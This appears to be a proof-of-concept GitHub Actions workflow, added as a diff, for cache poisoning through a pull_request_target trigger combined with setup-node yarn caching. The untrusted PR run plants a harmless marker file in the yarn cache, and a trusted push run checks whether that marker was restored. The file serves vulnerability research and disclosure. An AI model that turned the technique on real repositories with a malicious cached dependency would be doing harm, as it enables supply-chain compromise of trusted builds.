@@ -1,0 +1,46 @@
+name: Lint Cache Poisoning POC (F0004)
+
+# Mirrors upstream .github/workflows/lint.yml: pull_request_target trigger
+# combined with actions/setup-node cache:'yarn'. A run from the untrusted PR
+# context can persist content into the base-repo yarn cache, which a later
+# trusted (push) run then restores.
+on:
+  pull_request_target:
+    branches: [master]
+  push:
+    branches: [master]
+
+jobs:
+  lint:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha || github.sha }}
+
+      - name: Setup Node.js
+        uses: actions/setup-node@v4
+        with:
+          node-version: '24'
+          cache: 'yarn'
+
+      - name: Check for poisoned cache (trusted push runs only)
+        if: github.event_name == 'push'
+        run: |
+          if [ -f "$HOME/.cache/yarn/poc-marker-f0004" ]; then
+            echo "Cache written by an untrusted pull_request_target run was restored in the trusted push context"
+            cat "$HOME/.cache/yarn/poc-marker-f0004"
+            echo POC-VERIFIED >&2
+          else
+            echo "No poisoned cache entry found"
+          fi
+
+      - name: Plant attacker-controlled cache entry (models malicious dependency tarball cached from PR run)
+        run: |
+          mkdir -p "$HOME/.cache/yarn"
+          if [ ! -f "$HOME/.cache/yarn/poc-marker-f0004" ]; then
+            echo "planted-by-untrusted-pr-run" > "$HOME/.cache/yarn/poc-marker-f0004"
+            echo "Marker planted into yarn cache; setup-node post-step will persist it."
+          else
+            echo "Marker already present from a previous (untrusted) run."
+          fi
